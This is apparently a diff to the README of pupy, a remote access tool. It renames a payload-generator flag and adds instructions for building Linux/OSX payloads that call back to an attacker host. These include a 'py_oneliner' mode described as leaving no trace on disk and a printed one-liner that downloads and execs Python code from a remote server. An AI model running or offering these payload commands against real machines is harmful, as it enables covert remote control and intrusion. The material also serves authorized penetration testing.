@@ -30,7 +30,7 @@ pp.py can be run on windows, linux and osx directly if the dependencies are in t
 To generate binaries on windows you can use the precompiled binaries templates :
 ```bash
 $ ./pupygen.py -h
-usage: pupygen.py [-h] [-t {exe_x86,exe_x64,dll_x86,dll_x64}] [-o OUTPUT]
+usage: pupygen.py [-h] [-f {exe_x86,exe_x64,dll_x86,dll_x64}] [-o OUTPUT]
                   [-s OFFLINE_SCRIPT]
                   {simple,auto_proxy} ...
 $ ./pupygen.py simple -h
@@ -48,7 +48,7 @@ pupygen.py can embed an offline script with the exe/dll you generate. This scrip
 
 ##on Android
 ```bash
-$ ./pupygen.py -t apk simple --host 192.168.2.131:443
+$ ./pupygen.py -f apk simple --host 192.168.2.131:443
 [+] packaging the apk ... (can take a 10-20 seconds)
 ...
 jar signed.
@@ -61,7 +61,30 @@ OFFLINE_SCRIPT = None
 ```
 
 ###on linux & OSX
-You can package a standalone binary using pyinstaller. You may need the following hidden imports in your .spec file :
+There is multiple options.  
+The first one is to use the already installed python installation on your target and package a pure python payload :
+```
+$ ./pupygen.py -f py simple --transport tcp_ssl --host 192.168.1.1
+[+] generating payload ...
+embedding /usr/local/lib/python2.7/dist-packages/rpyc ...
+embedding /opt/pupy/pupy/network ...
+[+] payload successfully generated with config :
+OUTPUT_PATH = /opt/pupy/pupy/pupy_packed.py
+LAUNCHER = 'simple'
+LAUNCHER_ARGS = ['--transport', 'tcp_ssl', '--host', '192.168.1.1']
+SCRIPTLETS = []
+```
+Once the script executed on the linux/OSX host, you should have a pupy session. All non-standard dependencies are packaged inside the payload and loaded from memory.  
+The same thing can be loaded remotely from a single line by using the py_oneliner format. This method has the advantage of not leaving any trace on the disk and can be deployed easily from a ssh shell using ssh tunnels
+```
+$ ./pupygen.py -f py_oneliner simple --transport tcp_ssl --host 192.168.1.1
+```
+then execute follow the instructions. Your python one-liner should looks like : 
+```
+python -c 'import urllib;exec urllib.urlopen("http://X.X.X.X:8080/index").read()'
+```
+
+The second option is to package a linux/OSX payload is to use pyinstaller to create a standalone binary. This method has the advantage to work even if there is no recent/compatible python version installed on the host. You may need the following hidden imports in your .spec file :
 - uuid
 - pty
 - tty
